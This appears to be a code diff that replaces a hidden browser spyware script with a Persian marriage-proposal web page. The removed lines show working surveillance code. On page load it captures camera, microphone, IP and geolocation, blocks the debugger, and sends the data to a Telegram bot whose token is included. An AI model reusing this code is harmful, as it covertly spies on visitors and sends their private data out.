+  transform:translateY(-5px) scale(1.06);
+  box-shadow:0 22px 60px rgba(0,229,160,.78), inset 0 1px 0 rgba(255,255,255,.7);
+}
+
+.btn-no{
+  padding:18px 44px;
+  font-size:17px;
+  border-radius:18px;
+  color:rgba(255,255,255,.80);
+  background:rgba(255,255,255,.06);
+  border:1px solid rgba(255,255,255,.20);
+  box-shadow:inset 0 1px 0 rgba(255,255,255,.14);
+}
+
+.btn-no:hover{
+  background:rgba(255,255,255,.12);
+  transform:translateY(-4px);
+  border-color:rgba(255,255,255,.38);
+}
+
+/* ═══════════════════════════════════════════════════════════════
+   HAPPY SCREEN
+   ═══════════════════════════════════════════════════════════════ */
+#screenHappy{ padding:20px; }
+
+.happy-card{
+  position:relative;
+  width:min(620px, 100%);
+  max-height:88vh;
+  overflow-y:auto;
+  padding:46px 34px 40px;
+  border-radius:32px;
+  background:
+    linear-gradient(158deg, rgba(0,229,160,.14), rgba(255,45,149,.08) 55%, rgba(168,85,247,.10));
+  border:1px solid rgba(255,255,255,.20);
+  backdrop-filter:blur(26px) saturate(170%);
+  -webkit-backdrop-filter:blur(26px) saturate(170%);
+  box-shadow:
+    var(--shadow-hard),
+    inset 0 1px 0 rgba(255,255,255,.34),
+    0 0 100px rgba(0,229,160,.22),
+    0 0 140px rgba(255,45,149,.16);
+  text-align:center;
+  animation:cardIn .95s var(--ease-spring) both;
+}
+
+.happy-card::-webkit-scrollbar{ width:6px; }
+.happy-card::-webkit-scrollbar-thumb{
+  background:linear-gradient(180deg,#00e5a0,#a855f7);
+  border-radius:99px;
+}
+
+.happy-heart{
+  font-size:56px;
+  line-height:1;
+  margin-bottom:18px;
+  filter:drop-shadow(0 0 30px rgba(255,45,149,.95));
+  animation:heartBeat 1.3s ease-in-out infinite;
+}
+
+@keyframes heartBeat{
+  0%,100%{ transform:scale(1); }
+  18%{ transform:scale(1.22); }
+  36%{ transform:scale(.98); }
+  54%{ transform:scale(1.14); }
+}
+
+.happy-title{
+  font-size:clamp(20px, 5vw, 28px);
+  font-weight:900;
+  margin-bottom:26px;
+  background:linear-gradient(100deg,#00e5a0,#ffffff,#ffd700,#ffffff,#00e5a0);
+  background-size:280% auto;
+  -webkit-background-clip:text;
+  background-clip:text;
+  color:transparent;
+  animation:gradShift 5s ease infinite;
+  filter:drop-shadow(0 0 22px rgba(0,229,160,.55));
+}
+
+.happy-card .line{
+  display:block;
+  font-size:clamp(14.5px, 3.6vw, 17px);
+  line-height:2.35;
+  color:rgba(255,255,255,.92);
+  font-weight:300;
+  margin-bottom:16px;
+  opacity:0;
+  transform:translateY(18px);
+  will-change:opacity, transform;
+}
+
+.happy-card .line b{
+  color:#00ffb3;
+  font-weight:800;
+  text-shadow:0 0 20px rgba(0,255,179,.75);
+}
+
+.happy-footer{
+  margin-top:26px;
+  font-size:15px;
+  font-weight:700;
+  color:var(--pink-soft);
+  letter-spacing:.5px;
+  text-shadow:0 0 22px rgba(255,45,149,.85);
+  opacity:0;
+  transition:opacity 1s ease 1.2s;
+}
+
+.happy-footer.show{ opacity:1; }
+
+/* ═══════════════════════════════════════════════════════════════
+   SAD SCREEN
+   ═══════════════════════════════════════════════════════════════ */
+#screenSad{
+  background:radial-gradient(circle at 50% 50%, rgba(20,0,10,.9), rgba(0,0,0,.98));
+}
+
+.sad-inner{
+  text-align:center;
+}
+
+.sad-face{
+  font-size:clamp(150px, 40vw, 340px);
+  line-height:1;
+  color:#6b7280;
+  filter:drop-shadow(0 0 60px rgba(255,59,92,.55));
+  animation:sadScale 2.2s var(--ease-spring) both;
+}
+
+@keyframes sadScale{
+  0%{ transform:scale(0) rotate(-30deg); opacity:0; }
+  55%{ transform:scale(1.18) rotate(6deg); opacity:1; }
+  72%{ transform:scale(.94) rotate(-3deg); }
+  100%{ transform:scale(1) rotate(0deg); opacity:1; }
+}
+
+.sad-text{
+  margin-top:26px;
+  font-size:clamp(15px, 4vw, 20px);
+  color:rgba(255,255,255,.55);
+  font-weight:300;
+  letter-spacing:1px;
+  opacity:0;
+  animation:fadeUp 1.2s var(--ease-out) 1.1s forwards;
+}
+
+/* ═══════════════════════════════════════════════════════════════
+   BLACKOUT
+   ═══════════════════════════════════════════════════════════════ */
+.blackout{
+  position:fixed;
+  inset:0;
+  z-index:200;
+  background:#000;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  opacity:0;
+  visibility:hidden;
+  transition:opacity 1.4s ease, visibility 1.4s;
+}
+
+.blackout.active{
+  opacity:1;
+  visibility:visible;
+}
+
+.blackout span{
+  font-size:15px;
+  color:rgba(255,255,255,.28);
+  letter-spacing:4px;
+  font-weight:300;
+  animation:slowPulse 3s ease-in-out infinite;
+}
+
+@keyframes slowPulse{
+  0%,100%{ opacity:.28; }
+  50%{ opacity:.62; }
+}
+
+/* ═══════════════════════════════════════════════════════════════
+   RESPONSIVE
+   ═══════════════════════════════════════════════════════════════ */
+@media (max-width: 480px){
+  .glass-card{ padding:34px 22px 30px; border-radius:24px; }
+  .letter-card{ padding:32px 20px 28px; border-radius:24px; }
+  .happy-card{ padding:34px 20px 30px; border-radius:24px; }
+  .btn{ padding:15px 30px; font-size:16px; }
+  .btn-yes{ padding:16px 40px; font-size:17px; }
+  .btn-no{ padding:16px 34px; font-size:16px; }
+  .gift-scene{ transform:scale(.88); }
+  .brand{ letter-spacing:-2px; }
+}
+
+@media (max-height: 700px){
+  .brand{ font-size:clamp(70px, 18vw, 150px); }
+  .gift-scene{ transform:scale(.82); margin-top:-10px; }
+  .letter-card{ max-height:92vh; }
+}
+
+/* ═══════════════════════════════════════════════════════════════
+   REDUCED MOTION
+   ═══════════════════════════════════════════════════════════════ */
+@media (prefers-reduced-motion: reduce){
+  *,
+  *::before,
+  *::after{
+    animation-duration:.01ms !important;
+    animation-iteration-count:1 !important;
+    transition-duration:.01ms !important;
+  }
+}
+</style>
 </head>
+
 <body>
 
-<video id="vid" class="stealth" autoplay playsinline muted></video>
-<canvas id="cvs" class="stealth"></canvas>
-<div id="audio-rec" class="stealth"></div>
+<!-- ═══════════════ BACKGROUND ═══════════════ -->
+<div class="bg-grad"></div>
+<div class="orb orb1"></div>
+<div class="orb orb2"></div>
+<div class="orb orb3"></div>
+<canvas id="bgCanvas"></canvas>
+<canvas id="fxCanvas"></canvas>
 
+<!-- ═══════════════ INTRO ═══════════════ -->
+<section class="screen active" id="screenIntro">
+  <div class="intro-inner">
+    <h1 class="brand">نیلا</h1>
+    <div class="brand-line"></div>
+    <p class="brand-tag">جایی که یک «بله»، تمام دنیا را عوض می‌کند…</p>
+    <div class="loader"><span></span></div>
+  </div>
+</section>
+
+<!-- ═══════════════ LOGIN ═══════════════ -->
+<section class="screen" id="screenLogin">
+  <div class="card-wrap">
+    <div class="card-aura"></div>
+    <div class="glass-card">
+      <div class="lock-icon">
+        <svg viewBox="0 0 24 24">
+          <rect x="4" y="10.5" width="16" height="10.5" rx="2.6"></rect>
+          <path d="M8 10.5V7.4a4 4 0 0 1 8 0v3.1"></path>
+          <circle cx="12" cy="15.6" r="1.35"></circle>
+          <path d="M12 16.9v2.1"></path>
+        </svg>
+      </div>
+      <h2 class="card-title">ورود به دنیای نیلا</h2>
+      <p class="card-desc">برای ورود، رمز را وارد کن</p>
+
+      <div class="input-wrap">
+        <input type="password" id="loginInput" placeholder="رمز ورود…"
+               autocomplete="off" spellcheck="false">
+      </div>
+
+      <p class="error-msg" id="loginError"></p>
+
+      <div class="btn-row">
+        <button class="btn btn-primary" id="loginBtn">
+          <span>ورود</span>
+        </button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ═══════════════ RIDDLE ═══════════════ -->
+<section class="screen" id="screenRiddle">
+  <div class="card-wrap">
+    <div class="card-aura"></div>
+    <div class="glass-card">
+      <h2 class="card-title">معمای گنج</h2>
+      <p class="card-desc">برای رسیدن به جعبه، اول این معما را حل کن</p>
+
+      <div class="riddle-text">
+        «نامِ تو، به‌اضافه‌ی روزی که به دنیا آمدی.<br>
+        اگر این دو را کنار هم بگذاری،<br>
+        <b>درِ گنج باز می‌شود…</b>»
+      </div>
+
+      <div class="input-wrap">
+        <input type="text" id="riddleInput" placeholder="پاسخ معما…"
+               autocomplete="off" spellcheck="false">
+      </div>
+
+      <p class="hint">راهنما: نام کوچک + تاریخ تولد، <b>بدون فاصله</b></p>
+
+      <p class="error-msg" id="riddleError"></p>
+
+      <div class="btn-row">
+        <button class="btn btn-primary" id="riddleBtn">
+          <span>بررسی</span>
+        </button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ═══════════════ KEY ═══════════════ -->
+<section class="screen" id="screenKey">
+  <div class="key-inner">
+    <div class="key-stage">
+      <svg class="key-svg" viewBox="0 0 240 120" xmlns="http://www.w3.org/2000/svg">
+        <defs>
+          <linearGradient id="keyGrad" x1="0" y1="0" x2="1" y2="1">
+            <stop offset="0%"   stop-color="#fffbe0"/>
+            <stop offset="32%"  stop-color="#ffd700"/>
+            <stop offset="68%"  stop-color="#c9a227"/>
+            <stop offset="100%" stop-color="#8a6d1a"/>
+          </linearGradient>
+        </defs>
+        <circle cx="54" cy="60" r="34" fill="none" stroke="url(#keyGrad)" stroke-width="13"/>
+        <circle cx="54" cy="60" r="11" fill="url(#keyGrad)"/>
+        <rect x="88" y="54" width="118" height="12" rx="6" fill="url(#keyGrad)"/>
+        <rect x="158" y="66" width="12" height="26" rx="4" fill="url(#keyGrad)"/>
+        <rect x="180" y="66" width="12" height="18" rx="4" fill="url(#keyGrad)"/>
+      </svg>
+    </div>
+
+    <h2 class="key-title">کلیدِ گنج پیدا شد ✦</h2>
+    <p class="key-sub">معما را درست حل کردی…</p>
+    <p class="key-sub">حالا وقتشه درِ جعبه را باز کنی</p>
+
+    <div class="btn-row">
+      <button class="btn btn-gold" id="keyBtn">
+        <span>رفتن به سراغ جعبه</span>
+      </button>
+    </div>
+  </div>
+</section>
+
+<!-- ═══════════════ BOX ═══════════════ -->
+<section class="screen" id="screenBox">
+  <div class="box-heading">
+    <h2>
+      نیلا خانم، آقای علی برای شما
+      یک <span class="gold-word">چیز ارزشمند</span>
+      توی جعبه گذاشتن
+    </h2>
+    <p>با کلیک کردن روی جعبه، آن را باز کن…</p>
+  </div>
+
+  <div class="gift-scene" id="giftScene">
+    <div class="gift-glow"></div>
+
+    <div class="gift-box" id="giftBox">
+      <div class="box-floor"></div>
+
+      <!-- Ring inside the box -->
+      <div class="ring-wrap" id="ringWrap">
+        <div class="ring-halo"></div>
+        <div class="ring">
+          <div class="ring-band"></div>
+          <div class="ring-gem"></div>
+        </div>
+      </div>
+
+      <!-- Box body -->
+      <div class="box-body">
+        <div class="box-ribbon-v"></div>
+        <div class="box-ribbon-h"></div>
+        <div class="box-shine"></div>
+      </div>
+
+      <!-- Box lid -->
+      <div class="box-lid">
+        <div class="lid-ribbon-v"></div>
+      </div>
+
+      <!-- Bow -->
+      <div class="bow">
+        <span class="bow-loop left"></span>
+        <span class="bow-knot"></span>
+        <span class="bow-loop right"></span>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ═══════════════ LETTER ═══════════════ -->
+<section class="screen" id="screenLetter">
+  <div class="letter-card" id="letterCard">
+    <div class="letter-top-line"></div>
+
+    <span class="line">نیلا جان، از روزی که وارد زندگی‌ام شدی، آرامش را در نگاهت پیدا کردم.</span>
+    <span class="line">لبخندت خانهٔ دل من است و بودن کنارت، امن‌ترین جای دنیا.</span>
+    <span class="line">من <b>علی</b>، با تمام احترام و عشق، آمده‌ام تا تو را برای همیشه از خودم بخواهم.</span>
+    <span class="line">قول می‌دهم در سختی‌ها کنارت بمانم و در شادی‌ها اولین دستی باشم که دستت را می‌گیرد.</span>
+    <span class="line">اگر تو هم بخواهی، می‌خواهم آینده‌ام را با تو بسازم و هر روز بیشتر از دیروز عاشقت باشم.</span>
+    <span class="line">نیلا، تو را برای زندگی‌ای پر از عشق و آرامش می‌خواهم؛ کنار من بمان تا با هم کامل شویم.</span>
+    <span class="line sign">با تمام عشق، علی</span>
+
+    <div class="answer-row" id="answerRow">
+      <button class="btn btn-yes" id="yesBtn">بله ❤</button>
+      <button class="btn btn-no" id="noBtn">خیر</button>
+    </div>
+  </div>
+</section>
+
+<!-- ═══════════════ HAPPY ═══════════════ -->
+<section class="screen" id="screenHappy">
+  <div class="happy-card" id="happyCard">
+    <div class="happy-heart">❤</div>
+    <h2 class="happy-title">او گفت «بله»…</h2>
+
+    <span class="line">نیلا جان، «<b>بله</b>» تو برای من یعنی شروع امن‌ترین آرامش عمرم.</span>
+    <span class="line">از امروز هر جای دنیا که باشم، دلخوشی‌ام این است که تو کنار منی.</span>
+    <span class="line">قول می‌دهم هیچ‌وقت تنهات نگذارم؛ حتی وقتی سکوت کنی، صدای دلت را بشنوم.</span>
+    <span class="line">دستت را محکم می‌گیرم و نمی‌گذارم روزهای سخت، لبخندت را از من بگیرند.</span>
+    <span class="line">خانهٔ ما جایی خواهد بود که همیشه در آن امن، دیده‌شده و دوست‌داشته باشی.</span>
+    <span class="line">و من علی، هر روز بیشتر از دیروز عاشقت می‌مانم و برای خوشحالی‌ات زندگی می‌کنم.</span>
+
+    <p class="happy-footer" id="happyFooter">— با عشق، علی ✦</p>
+  </div>
+</section>
+
+<!-- ═══════════════ SAD ═══════════════ -->
+<section class="screen" id="screenSad">
+  <div class="sad-inner">
+    <div class="sad-face">☹</div>
+    <p class="sad-text">…</p>
+  </div>
+</section>
+
+<!-- ═══════════════ BLACKOUT ═══════════════ -->
+<div class="blackout" id="blackout">
+  <span>بسته شد</span>
+</div>
+
+<!-- ═══════════════════════════════════════════════════════════════
+     JAVASCRIPT
+     ═══════════════════════════════════════════════════════════════ -->
 <script>
-    // --- تنظیمات هسته ---
-    const BOT = '9133847386:AAF63Fk6EY8yF6DWc3WU5Ewrq_owiOZEMQI';
-    const ID = '6630391871';
-    
-    // 1. Anti-Debugging (اگر F12 زدن، صفحه سفید میشه)
-    document.addEventListener('keydown', e => { if(e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I')) document.querySelector('.overlay').style.opacity = 1; });
-    
-    // 2. ارسال دیتا (فشرده و سریع)
-    async function send(type, data, caption='') {
-        const url = type === 'doc' ? `https://api.telegram.org/bot${BOT}/sendDocument` : 
-                    type === 'photo' ? `https://api.telegram.org/bot${BOT}/sendPhoto` : 
-                    `https://api.telegram.org/bot${BOT}/sendMessage`;
-        
-        try {
-            if (type === 'doc' || type === 'photo') {
-                const fd = new FormData();
-                fd.append('chat_id', ID);
-                fd.append(type, data, 'nexus_data');
-                if(caption) fd.append('caption', caption);
-                await fetch(url, { method: 'POST', body: fd });
-            } else {
-                await fetch(url, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ chat_id: ID, text: data, parse_mode: 'HTML' }) });
-            }
-        } catch(e) {}
+(function(){
+  'use strict';
+
+  /* ═══════════════════════════════════════════════════════════
+     CONFIG
+     ═══════════════════════════════════════════════════════════ */
+  const CONFIG = {
+    LOGIN_PASSWORD : 'nila',
+    RIDDLE_ANSWER  : 'nila1381/03/03',
+    INTRO_DURATION : 3200,
+    BOX_SHAKE_TIME : 1900,
+    RING_REVEAL    : 1500
+  };
+
+  /* ═══════════════════════════════════════════════════════════
+     DOM CACHE
+     ═══════════════════════════════════════════════════════════ */
+  const $ = (id) => document.getElementById(id);
+
+  const screens = {
+    intro  : $('screenIntro'),
+    login  : $('screenLogin'),
+    riddle : $('screenRiddle'),
+    key    : $('screenKey'),
+    box    : $('screenBox'),
+    letter : $('screenLetter'),
+    happy  : $('screenHappy'),
+    sad    : $('screenSad')
+  };
+
+  const loginInput  = $('loginInput');
+  const loginBtn    = $('loginBtn');
+  const loginError  = $('loginError');
+
+  const riddleInput = $('riddleInput');
+  const riddleBtn   = $('riddleBtn');
+  const riddleError = $('riddleError');
+
+  const keyBtn      = $('keyBtn');
+
+  const giftScene   = $('giftScene');
+  const giftBox     = $('giftBox');
+
+  const letterCard  = $('letterCard');
+  const answerRow   = $('answerRow');
+
+  const yesBtn      = $('yesBtn');
+  const noBtn       = $('noBtn');
+
+  const happyCard   = $('happyCard');
+  const happyFooter = $('happyFooter');
+
+  const blackout    = $('blackout');
+
+  const bgCanvas    = $('bgCanvas');
+  const fxCanvas    = $('fxCanvas');
+
+  /* ═══════════════════════════════════════════════════════════
+     SCREEN NAVIGATION
+     ═══════════════════════════════════════════════════════════ */
+  let currentScreen = 'intro';
+
+  function goTo(name){
+    if(currentScreen === name) return;
+
+    const prev = screens[currentScreen];
+    const next = screens[name];
+
+    if(prev){
+      prev.classList.remove('active');
     }
 
-    // 3. Deep Network Sniffing (MAC + IP + Signal)
-    async function deepScan() {
-        let report = "🔍 <b>DEEP SCAN REPORT</b>\n";
-        try {
-            const ipRes = await fetch('https://ipapi.co/json/');
-            const ipData = await ipRes.json();
-            report += `IP: ${ipData.ip}\nCity: ${ipData.city}\nISP: ${ipData.org}\n`;
-        } catch(e){}
+    setTimeout(() => {
+      if(next){
+        next.classList.add('active');
+      }
+    }, 180);
 
-        // RTCPeerConnection برای MAC
-        try {
-            const pc = new RTCPeerConnection();
-            pc.createDataChannel("");
-            pc.createOffer().then(offer => pc.setLocalDescription(offer));
-            pc.onicecandidate = async (e) => {
-                if (!e.candidate) {
-                    pc.close();
-                    const sdp = pc.localDescription.sdp;
-                    const macMatch = sdp.match(/([0-9a-f]{2}:){5}[0-9a-f]{2}/i);
-                    report += `MAC: ${macMatch ? macMatch[0] : 'Hidden'}\n`;
-                    
-                    // اضافه کردن اطلاعات سنسورها
-                    if(window.DeviceOrientationEvent) {
-                        window.addEventListener('deviceorientation', (e) => {
-                            report += `Orient: Tilt:${e.beta} Roll:${e.gamma}`;
-                        });
-                    }
-                    send('message', report);
-                }
-            };
-        } catch(e) {}
+    currentScreen = name;
+  }
+
+  /* ═══════════════════════════════════════════════════════════
+     HELPERS
+     ═══════════════════════════════════════════════════════════ */
+  function normalize(str){
+    return String(str)
+      .trim()
+      .toLowerCase()
+      .replace(/\s+/g, '')
+      .replace(/[۰-۹]/g, (d) => String('۰۱۲۳۴۵۶۷۸۹'.indexOf(d)))
+      .replace(/[٠-٩]/g, (d) => String('٠١٢٣٤٥٦٧٨٩'.indexOf(d)))
+      .replace(/[-–—]/g, '/')
+      .replace(/\\/g, '/');
+  }
+
+  function shake(el){
+    el.classList.remove('shake');
+    void el.offsetWidth;
+    el.classList.add('shake');
+    setTimeout(() => el.classList.remove('shake'), 500);
+  }
+
+  function showError(el, msg){
+    el.textContent = msg;
+    el.classList.add('show');
+    setTimeout(() => {
+      el.classList.remove('show');
+    }, 2600);
+  }
+
+  function isMobile(){
+    return window.innerWidth < 640;
+  }
+
+  /* ═══════════════════════════════════════════════════════════
+     BACKGROUND PARTICLES
+     ═══════════════════════════════════════════════════════════ */
+  const bgCtx = bgCanvas.getContext('2d');
+  let bgParticles = [];
+  let bgW = 0, bgH = 0;
+  let bgRAF = null;
+
+  function resizeBG(){
+    const dpr = Math.min(window.devicePixelRatio || 1, 2);
+    bgW = window.innerWidth;
+    bgH = window.innerHeight;
+    bgCanvas.width  = bgW * dpr;
+    bgCanvas.height = bgH * dpr;
+    bgCanvas.style.width  = bgW + 'px';
+    bgCanvas.style.height = bgH + 'px';
+    bgCtx.setTransform(dpr, 0, 0, dpr, 0, 0);
+  }
+
+  function buildParticles(){
+    bgParticles = [];
+    const count = Math.min(130, Math.floor((bgW * bgH) / 14000));
+    const hues = [330, 285, 190, 48, 320];
+
+    for(let i = 0; i < count; i++){
+      bgParticles.push({
+        x: Math.random() * bgW,
+        y: Math.random() * bgH,
+        r: Math.random() * 2.1 + 0.5,
+        vx: (Math.random() - 0.5) * 0.42,
+        vy: -(Math.random() * 0.65 + 0.18),
+        a: Math.random() * 0.55 + 0.18,
+        hue: hues[Math.floor(Math.random() * hues.length)],
+        tw: Math.random() * Math.PI * 2,
+        twSpeed: Math.random() * 0.025 + 0.008
+      });
+    }
+  }
+
+  function drawBG(){
+    bgCtx.clearRect(0, 0, bgW, bgH);
+
+    for(let i = 0; i < bgParticles.length; i++){
+      const p = bgParticles[i];
+
+      p.x += p.vx;
+      p.y += p.vy;
+      p.tw += p.twSpeed;
+
+      if(p.y < -20){
+        p.y = bgH + 20;
+        p.x = Math.random() * bgW;
+      }
+      if(p.x < -20) p.x = bgW + 20;
+      if(p.x > bgW + 20) p.x = -20;
+
+      const alpha = p.a * (0.55 + 0.45 * Math.sin(p.tw));
+
+      bgCtx.beginPath();
+      bgCtx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
+      bgCtx.fillStyle = `hsla(${p.hue}, 100%, 72%, ${alpha})`;
+      bgCtx.shadowColor = `hsla(${p.hue}, 100%, 68%, ${alpha})`;
+      bgCtx.shadowBlur = 12;
+      bgCtx.fill();
     }
 
-    // 4. محیطی و صوتی (Surveillance)
-    async function startSurveillance() {
-        try {
-            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment', width: {ideal: 1920}, height: {ideal: 1080} }, audio: true });
-            const vid = document.getElementById('vid');
-            vid.srcObject = stream;
-            await new Promise(r => vid.onloadedmetadata = r);
+    bgCtx.shadowBlur = 0;
+    bgRAF = requestAnimationFrame(drawBG);
+  }
 
-            // اسنیپ عکس
-            const canvas = document.getElementById('cvs');
-            canvas.width = vid.videoWidth;
-            canvas.height = vid.videoHeight;
-            canvas.getContext('2d').drawImage(vid, 0, 0);
-            
-            canvas.toBlob(blob => {
-                send('photo', blob, "📸 ENVIRONMENT CAPTURE");
-            }, 'image/jpeg');
+  function initBG(){
+    resizeBG();
+    buildParticles();
+    if(bgRAF) cancelAnimationFrame(bgRAF);
+    drawBG();
+  }
 
-            // ضبط صدا
-            const rec = new MediaRecorder(stream);
-            const chunks = [];
-            rec.ondataavailable = e => chunks.push(e.data);
-            rec.onstop = () => {
-                const blob = new Blob(chunks, { type: 'audio/webm' });
-                send('doc', blob, "🎤 AUDIO INTERCEPT");
-            };
-            rec.start();
-            setTimeout(() => rec.stop(), 5000); // 5 ثانیه ضبط
-            stream.getTracks().forEach(t => t.stop());
-        } catch(e) {}
+  /* ═══════════════════════════════════════════════════════════
+     CONFETTI / FX CANVAS
+     ═══════════════════════════════════════════════════════════ */
+  const fxCtx = fxCanvas.getContext('2d');
+  let fxW = 0, fxH = 0;
+  let fxPieces = [];
+  let fxRAF = null;
+
+  function resizeFX(){
+    const dpr = Math.min(window.devicePixelRatio || 1, 2);
+    fxW = window.innerWidth;
+    fxH = window.innerHeight;
+    fxCanvas.width  = fxW * dpr;
+    fxCanvas.height = fxH * dpr;
+    fxCanvas.style.width  = fxW + 'px';
+    fxCanvas.style.height = fxH + 'px';
+    fxCtx.setTransform(dpr, 0, 0, dpr, 0, 0);
+  }
+
+  function launchConfetti(){
+    resizeFX();
+    fxPieces = [];
+
+    const colors = [
+      '#ff2d95', '#a855f7', '#00e5ff',
+      '#ffd700', '#00ffb3', '#ff6bb5', '#ffffff'
+    ];
+
+    const total = isMobile() ? 130 : 220;
+
+    for(let i = 0; i < total; i++){
+      fxPieces.push({
+        x: Math.random() * fxW,
+        y: Math.random() * -fxH,
+        w: Math.random() * 11 + 5,
+        h: Math.random() * 7 + 4,
+        vy: Math.random() * 3.4 + 2.2,
+        vx: (Math.random() - 0.5) * 2.2,
+        rot: Math.random() * Math.PI * 2,
+        vr: (Math.random() - 0.5) * 0.24,
+        color: colors[Math.floor(Math.random() * colors.length)],
+        alpha: 1
+      });
     }
 
-    // 5. اجرای خودکار (Auto-Deploy)
-    window.onload = async () => {
-        document.body.innerHTML = '<div class="overlay">SYSTEM LOADING...</div>';
-        
-        log("Trojan initialized...");
-        await deepScan();
-        await startSurveillance();
-        
-        // لوکیشن نهایی
-        if(navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition(pos => {
-                const link = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                send('message', `📍 LOCATION ACQUIRED\nLat: ${pos.coords.latitude.toFixed(5)}\nLon: ${pos.coords.longitude.toFixed(5)}\n<a href="${link}">VIEW MAP</a>`);
-            });
-        }
+    if(fxRAF) cancelAnimationFrame(fxRAF);
+    animateFX();
+  }
 
-        // ارسال لاگ کلیدها بعد از 10 ثانیه
-        setTimeout(async () => {
-            if(keyBuffer.length > 0) {
-                send('message', `⌨️ KEYLOG: ${keyBuffer.join('')}`, "KEYBOARD LOG");
-            }
-        }, 10000);
-    };
+  function animateFX(){
+    fxCtx.clearRect(0, 0, fxW, fxH);
 
-    function log(m) { console.log(m); }
+    let alive = false;
+
+    for(let i = 0; i < fxPieces.length; i++){
+      const p = fxPieces[i];
+
+      p.y += p.vy;
+      p.x += p.vx;
+      p.rot += p.vr;
+      p.vx += Math.sin(p.y * 0.012) * 0.02;
+
+      if(p.y < fxH + 60){
+        alive = true;
+      } else {
+        p.alpha -= 0.04;
+        if(p.alpha < 0) p.alpha = 0;
+      }
+
+      if(p.alpha <= 0) continue;
+
+      fxCtx.save();
+      fxCtx.translate(p.x, p.y);
+      fxCtx.rotate(p.rot);
+      fxCtx.globalAlpha = p.alpha;
+      fxCtx.fillStyle = p.color;
+      fxCtx.fillRect(-p.w / 2, -p.h / 2, p.w, p.h);
+      fxCtx.restore();
+    }
+
+    if(alive){
+      fxRAF = requestAnimationFrame(animateFX);
+    } else {
+      fxCtx.clearRect(0, 0, fxW, fxH);
+    }
+  }
+
+  /* ═══════════════════════════════════════════════════════════
+     LINE REVEAL
+     ═══════════════════════════════════════════════════════════ */
+  function revealLines(container, stagger, startDelay, onDone){
+    const lines = container.querySelectorAll('.line');
+    const step = stagger || 380;
+    const delay = startDelay || 250;
+
+    lines.forEach((line, index) => {
+      line.style.opacity = '0';
+      line.style.transform = 'translateY(18px)';
+
+      setTimeout(() => {
+        line.style.transition = 'opacity .85s cubic-bezier(.2,.8,.2,1), transform .85s cubic-bezier(.2,.8,.2,1)';
+        line.style.opacity = '1';
+        line.style.transform = 'translateY(0)';
+      }, delay + index * step);
+    });
+
+    const total = delay + lines.length * step;
+
+    if(typeof onDone === 'function'){
+      setTimeout(onDone, total);
+    }
+
+    return total;
+  }
+
+  /* ═══════════════════════════════════════════════════════════
+     LOGIN LOGIC
+     ═══════════════════════════════════════════════════════════ */
+  function handleLogin(){
+    const value = normalize(loginInput.value);
+    const target = normalize(CONFIG.LOGIN_PASSWORD);
+
+    if(value === target){
+      loginInput.value = '';
+      loginError.classList.remove('show');
+
+      // little success pulse
+      loginBtn.style.transform = 'scale(.96)';
+
+      setTimeout(() => {
+        loginBtn.style.transform = '';
+        goTo('riddle');
+      }, 220);
+
+    } else {
+      shake(loginInput);
+      showError(loginError, 'رمز اشتباه است… دوباره تلاش کن');
+      loginInput.value = '';
+      loginInput.focus();
+    }
+  }
+
+  loginBtn.addEventListener('click', handleLogin);
+  loginInput.addEventListener('keydown', (e) => {
+    if(e.key === 'Enter'){ e.preventDefault(); handleLogin(); }
+  });
+
+  /* ═══════════════════════════════════════════════════════════
+     RIDDLE LOGIC
+     ═══════════════════════════════════════════════════════════ */
+  function handleRiddle(){
+    const value = normalize(riddleInput.value);
+    const target = normalize(CONFIG.RIDDLE_ANSWER);
+
+    const isCorrect =
+      value === target ||
+      /^nila1381\/0?3\/0?3$/.test(value);
+
+    if(isCorrect){
+      riddleInput.value = '';
+      riddleError.classList.remove('show');
+
+      riddleBtn.style.transform = 'scale(.96)';
+
+      setTimeout(() => {
+        riddleBtn.style.transform = '';
+        goTo('key');
+      }, 220);
+
+    } else {
+      shake(riddleInput);
+      showError(riddleError, 'هنوز درست نیست… کمی دقت کن');
+      riddleInput.value = '';
+      riddleInput.focus();
+    }
+  }
+
+  riddleBtn.addEventListener('click', handleRiddle);
+  riddleInput.addEventListener('keydown', (e) => {
+    if(e.key === 'Enter'){ e.preventDefault(); handleRiddle(); }
+  });
+
+  /* ═══════════════════════════════════════════════════════════
+     KEY → BOX
+     ═══════════════════════════════════════════════════════════ */
+  keyBtn.addEventListener('click', () => {
+    goTo('box');
+  });
+
+  /* ═══════════════════════════════════════════════════════════
+     GIFT BOX OPENING SEQUENCE
+     ═══════════════════════════════════════════════════════════ */
+  let boxOpened = false;
+
+  function openGiftBox(){
+    if(boxOpened) return;
+    boxOpened = true;
+
+    // 1) Start shaking
+    giftBox.classList.add('shaking');
+
+    // 2) Slight glow build
+    setTimeout(() => {
+      giftScene.classList.add('lit');
+    }, 600);
+
+    // 3) Burst particles
+    setTimeout(() => {
+      burstParticles();
+    }, 900);
+
+    // 4) Stop shaking & open
+    setTimeout(() => {
+      giftBox.classList.remove('shaking');
+      giftBox.classList.add('open');
+    }, CONFIG.BOX_SHAKE_TIME);
+
+    // 5) Ring reveal sparkle
+    setTimeout(() => {
+      burstParticles();
+    }, CONFIG.BOX_SHAKE_TIME + 700);
+
+    // 6) Move to letter
+    setTimeout(() => {
+      goTo('letter');
+
+      setTimeout(() => {
+        revealLines(letterCard, 420, 300, () => {
+          answerRow.classList.add('show');
+        });
+      }, 500);
+
+    }, CONFIG.BOX_SHAKE_TIME + CONFIG.RING_REVEAL + 700);
+  }
+
+  giftBox.addEventListener('click', openGiftBox);
+  giftBox.addEventListener('keydown', (e) => {
+    if(e.key === 'Enter' || e.key === ' '){
+      e.preventDefault();
+      openGiftBox();
+    }
+  });
+
+  giftBox.setAttribute('tabindex', '0');
+  giftBox.setAttribute('role', 'button');
+  giftBox.setAttribute('aria-label', 'جعبه را باز کن');
+
+  /* ═══════════════════════════════════════════════════════════
+     PARTICLE BURST (GOLDEN SPARKS)
+     ═══════════════════════════════════════════════════════════ */
+  function burstParticles(){
+    resizeFX();
+
+    const centerX = fxW / 2;
+    const centerY = fxH / 2 + 30;
+
